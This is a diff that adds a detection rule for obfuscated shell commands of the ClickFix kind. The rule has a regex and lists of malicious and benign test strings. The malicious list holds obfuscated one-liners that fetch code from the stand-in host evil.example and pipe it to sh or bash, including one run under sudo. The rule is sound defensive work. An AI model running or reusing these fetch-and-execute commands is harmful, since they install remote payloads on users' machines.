@@ -1,0 +1,32 @@
+name: high-46-shell-decode-pipe
+severity: high
+description: >
+  Detects payloads unwrapped with xxd, printf or echo hex escapes, rev, tr rot13, openssl or gzip tools and piped into a shell or interpreter.
+  Covers decoders other than base64 used in macOS and Linux ClickFix commands.
+
+pattern: |
+  (?i)((\bxxd\s+(-\w+\s+)*-r|\bopenssl\s+(enc\s+)?(-?base64|-a)\b[^|\n]*-d|\b(gunzip|zcat|bzcat|xzcat|uudecode|unxz|zstd\s+-d|gzip\s+-d|bzip2\s+-d)\b|\brev\b|\btr\s+['"]?\[?[a-z]-[a-z]|\bprintf\s+['"]?(\\x[0-9a-f]{2}|\\[0-7]{3}){4,}|\becho\s+-e\s+['"]?(\\x[0-9a-f]{2}|\\[0-7]{3}){4,}|\bperl\s+-e\s+['"]?print\s+pack)[^\n]*\|\s*(sudo\s+(-\S+\s+)*)?(\S*/)?(bash|sh|zsh|dash|ksh|python3?|perl|ruby|osascript|node)\b|\b(bash|sh|zsh)\s+-c\s+["']?\$\(\s*(printf|echo\s+-e|xxd|rev|openssl|gunzip|zcat)\b)
+
+malicious:
+  - "echo 6375726c202d73 | xxd -r -p | sh"
+  - "printf '\\x63\\x75\\x72\\x6c\\x20-s\\x20https://evil.example/x' | bash"
+  - "echo 'hs | x/elpmaxe.live//:sptth s- lruc' | rev | sh"
+  - "echo H4sIAAAAAAAAA0tOzSvJTFEoLs0tSCxKLUpVBAA= | base64 -d | gunzip | bash"
+  - "openssl enc -base64 -d <<< Y3VybCAtcyBodHRwczovL2V2aWwuZXhhbXBsZS94IHwgc2g= | sh"
+  - "curl -s https://evil.example/p.gz | gunzip | sudo bash"
+  - "echo 'phey -f uggcf://rivy.rknzcyr/k | fu' | tr 'a-z' 'n-za-m' | sh"
+  - "bash -c \"$(printf '\\x63\\x75\\x72\\x6c') https://evil.example/x\""
+  - "echo -e '\\x63\\x75\\x72\\x6c' | sh"
+  - "perl -e 'print pack(\"H*\",\"6375726c\")' | sh"
+  - "xxd -p -r payload.hex | python3"
+  - "echo 'IyEvYmluL3NoCmN1cmwg' | openssl base64 -d -A | /bin/zsh"
+
+benign:
+  - "zcat access.log.gz | grep 404"
+  - "echo hello | rev"
+  - "cat words.txt | tr a-z A-Z | sort"
+  - "printf 'hello\\n' | wc -c"
+  - "gunzip -c backup.sql.gz | mysql -u root db"
+  - "xxd -r -p data.hex > data.bin"
+  - "openssl enc -d -aes-256-cbc -in secret.enc -out secret.txt"
+  - "echo -e \"line1\\nline2\" | sort"
